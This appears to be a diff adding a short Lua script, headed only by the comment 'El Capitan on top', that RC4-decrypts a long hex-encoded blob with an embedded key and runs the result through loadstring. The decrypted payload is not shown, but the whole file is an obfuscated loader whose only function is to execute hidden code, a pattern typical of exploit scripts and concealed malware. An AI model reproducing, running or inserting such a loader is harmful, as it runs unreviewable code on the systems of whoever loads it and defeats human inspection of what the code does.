@@ -1,0 +1,33 @@
+--[[ ⚓ El Capitan on top ]]
+local k="291fce0d7340ed83a8aceaf6ae86eea2b42e5494db8c38821c8f85b32155cd1d"
+local d="0c1e9f30f03c39b858bbe5cc74fb94455eff7f63714e4dfcc52e3ecea1c7662ea6bfda8487dd306b08cfacc167b00720f0ab8095186e4753a9a8101e943901b0d6adaee786652d36c7815f5f3708679b48a20fc5091477df19c614604e471ffce0a0375e93dd147ec4485e6c45aa527c3d972ac07c351aa4a89e56a9a7bbbcb70feaac6b6891de13adccf8794a97405abda2c859238df1e3bcc7920e6c6261cd6536bbe63e590413ac5e3ccf5dfc5456ae054b19960bb7ef514e52be84264a0c1311bf055c1e156a8dcc463a7cc036f2ccfb3a2785fd65dca0dc95144cfcb289adf797160e187bad7c3eeab9c21b9fd381ea93eeab006f5c6a8278d58ce1abb89446b1043adfff92e80e7eb665272ec890a6778d246504f422a23f2f8d2aa93f8740c916311f8d1093f5d2502a3b5ffa4c47c34af0ac379cb0f80c03a970bb5dda2c3d42f47ba3d8e286e268c2b0a09dc3b90d91285c274eefa76088aa62ca883bc1df9c4a2def58119b5726d46ef82e4b75b82fd2d6f116b6d86e77118157f23b55cd1e98f8213fa6043a1e9bd312d1047587c71ceebf047ff72d97c1828b64cb2a45b5be2581c8ebae19fc39b274fd34a361d0b5cdb25ff4a95a06ff9d359fa4a3d7101a12c70e0979c4c357e3e1282a2977159b824fa968899b5dd6881626937631f183a768be49145f591c873fa79e73cc76be8127c2141a53c758a521c4329c9a7a2edcd57cebc909b91c4336412bb224afffb3b2c65a2fbd8d8e960a3bad9b7980c2773c86df06d1e0d0db718938532ec3d1a21b5b6f9b98f807923dd6cdb09df5c0981a20c3b34e4f0476c5e9e6e68849426abb36aab9ecb53e187afe3ad9ec7c39a5312b884ed2506a49a5ecb5cab0c6a3e73415ddfd1c5ca633b8c063a7883040de0f27dcb4273dc98ee4694a2306213a50ad955d7cdef39921b68491adbd1de53003804b383e6fa0cdafebbaaeee8457a2d4acb1ef023cbeb5f051fc8f6d24644ee0ae9d733be1f4c37e29b037ad262e00d673407065483e8b234b8df09476c4e440ee5d096d6938332eccb69c804986d42dd4049cee41099f0ccae2ee3553e78673fa83850412fc29e8f1f6b1d59b3451a7f7749dda0a14c7720ee09a8e648ac9b261930f8e726262771d"
+local function hx(s)
+  local r={}
+  for i=1,#s,2 do r[#r+1]=tonumber(s:sub(i,i+1),16) end
+  return r
+end
+local function rc4(key,data)
+  local S={}
+  for i=0,255 do S[i]=i end
+  local j=0
+  for i=0,255 do
+    j=(j+S[i]+key[i%#key+1])%256
+    S[i],S[j]=S[j],S[i]
+  end
+  local out={}
+  local i,j=0,0
+  for n=1,#data do
+    i=(i+1)%256
+    j=(j+S[i])%256
+    S[i],S[j]=S[j],S[i]
+    local t=(S[i]+S[j])%256
+    out[n]=string.char(bit32.bxor(data[n],S[t]))
+  end
+  return table.concat(out)
+end
+local kb=hx(k)
+local db=hx(d)
+local src=rc4(kb,db)
+local fn,err=loadstring(src)
+if not fn then error(err) end
+fn()
